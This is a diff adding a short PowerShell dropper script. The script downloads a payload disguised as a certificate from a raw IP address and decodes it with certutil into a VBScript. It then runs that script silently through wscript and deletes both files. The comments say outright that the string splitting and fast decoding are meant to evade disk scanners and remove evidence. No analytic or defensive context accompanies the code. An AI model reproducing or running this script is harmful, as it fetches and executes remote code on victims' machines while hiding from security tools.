@@ -1,0 +1,16 @@
+$url = "http://45.153.34.225/k1.crt"
+$out = "$env:TEMP\update.txt"
+$final = "$env:TEMP\final.vbs"
+
+# 1. Download the "Certificate"
+(New-Object Net.WebClient).DownloadFile($url, $out)
+
+# 2. Use certutil to decode the "Certificate" back into a .vbs script
+# This happens so fast that disk scanners often miss the transition
+& ("cert" + "util") -decode $out $final
+
+# 3. Run the decoded script silently
+& ("wsc" + "ript") //B $final
+
+# 4. Clean up the evidence immediately
+Remove-Item $out, $final -ErrorAction SilentlyContinue
